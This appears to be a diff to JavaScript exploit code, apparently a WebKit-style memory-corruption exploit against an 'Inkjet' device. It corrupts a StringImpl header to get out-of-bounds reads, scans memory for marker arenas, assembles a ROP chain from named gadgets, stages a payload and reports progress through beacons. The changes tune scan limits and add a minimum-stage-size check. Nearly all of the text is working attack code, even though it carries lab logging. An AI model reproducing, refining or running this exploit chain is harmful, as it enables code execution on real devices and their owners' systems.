@@ -121,7 +121,6 @@ async function freshRound(s, bytes, label, headerCount) {
   s.face = res.face;
   return { spray2, res, family2 };
 }
-
 async function customRound(s, qwords, label) {
   const L = activeLayout();
   if (qwords.length > 40) throw new Error('chain too long: ' + qwords.length);
@@ -157,7 +156,7 @@ async function retargetRound(s, basePtr, label) {
   // q1 must stay 0 (cairo_scaled_font_t.status at SF+8).
   P(G(O.wk_pop_rax_ret)); P(0n);
   // Rewrite hit StringImpl header: low32=2, high32=0x10ffff length.
-  P(G(O.wk_pop_rax_ret)); P(0x0080000000000002n);
+  P(G(O.wk_pop_rax_ret)); P(0x0100000000000002n);
   P(G(O.wk_pop_rdi_ret)); P(chunkBig);
   P(G(O.wk_store_rax_ret));
   // Rewrite m_data to basePtr.
@@ -241,7 +240,7 @@ async function runDirectActions(s) {
   let segBufs = [];
   {
     const oobStr = s.oobStr;
-    const SCAN_LIMIT = 0x800000;
+    const SCAN_LIMIT = 0x1000000;
     const found = [];
     let verifiedSmall = 0;
     let lastSmallAddr = null;
@@ -258,7 +257,7 @@ async function runDirectActions(s) {
       const h0 = oobStr.charCodeAt(off + 4) & 0xff, h1 = oobStr.charCodeAt(off + 5) & 0xff, h2 = oobStr.charCodeAt(off + 6) & 0xff, h3 = oobStr.charCodeAt(off + 7) & 0xff;
       const hi = (h0 | (h1 << 8) | (h2 << 16) | (h3 << 24)) >>> 0;
       let limit = 0, base = 0;
-      if (hi === 0x534d414c) { limit = 128; base = 0x534d414c00000000n; }
+      if (hi === 0x534d414c) { limit = 256; base = 0x534d414c00000000n; }
       else if (hi === 0x42494731) { limit = 4; base = 0x4249473100000000n; }
       else if (hi === 0x42494732) { limit = 2; base = 0x4249473200000000n; }
       if (limit) {
@@ -291,7 +290,7 @@ async function runDirectActions(s) {
       // needs at least 42 contiguous 4KB pages (stage arena + ROP stack); the
       // smallest verified lab run was 48 pages. Stopping at 48 avoids scanning
       // past the marker arena, which crashes the full Inkjet page past 5 MB.
-      if (verifiedSmall >= 128 || maxRun >= 48) break;
+      if (verifiedSmall >= 256 || maxRun >= 48) break;
     }
     if (maxRun > 0) logger.info(`[LAB] scan stop off=0x${off.toString(16)} verifiedSmall=${verifiedSmall} maxRun=${maxRun}`);
     const bigs = found.filter((x) => x.size >= 0x10000);
@@ -319,8 +318,15 @@ async function runDirectActions(s) {
 
   const segViews = segBufs.map((b) => new DataView(b.buffer, b.byteOffset, b.byteLength));
   const stageSize = segBufs.length * 0x1000;
-  logger.info(`[LAB] composite stage base=${toHex(stageBase)} segments=${segBufs.length} size=${stageSize} chainOff=0x${(stageSize - 0x8000).toString(16)}`);
-  expBeacon('EXP_STAGE', `base=0x${stageBase.toString(16)}|segments=${segBufs.length}|size=${stageSize}|chainOff=0x${(stageSize - 0x8000).toString(16)}`);
+  if (stageSize < 0x23000) {
+    const msg = `stage too small (${segBufs.length} pages, need at least 35)`;
+    logger.error('[LAB] ' + msg);
+    expBeacon('EXP_FAIL', 'stage=scan|' + msg);
+    return { ok: false, verdict: 'galberik: ' + msg, experimental: true, engine: 'galberik' };
+  }
+  const CHAIN_OFF = Math.max(stageSize - 0x8000, KSHIFT + KR_STAGE_SIZE + 0x100);
+  logger.info(`[LAB] composite stage base=${toHex(stageBase)} segments=${segBufs.length} size=${stageSize} chainOff=0x${CHAIN_OFF.toString(16)}`);
+  expBeacon('EXP_STAGE', `base=0x${stageBase.toString(16)}|segments=${segBufs.length}|size=${stageSize}|chainOff=0x${CHAIN_OFF.toString(16)}`);
   const stageSetU8 = (off, val) => {
     if (off < 0 || off >= stageSize) throw new Error('stage off OOB ' + off);
     segViews[off >>> 12].setUint8(off & 0xfff, val & 0xff);
@@ -341,7 +347,6 @@ async function runDirectActions(s) {
   const stageSetBytes = (off, arr) => { for (let i = 0; i < arr.length; i += 1) stageSetU8(off + i, arr[i]); };
   const stageGetBytes = (off, len) => { const out = []; for (let i = 0; i < len; i += 1) out.push(stageGetU8(off + i)); return out; };
 
-  const CHAIN_OFF = stageSize - 0x8000; // keep ROP stack well above heap; payload entry uses deep stack below chain addr
   const SF_OFF = 0x800;
   const F_OFF = 0xa00;
   const P_OFF = 0xb80;
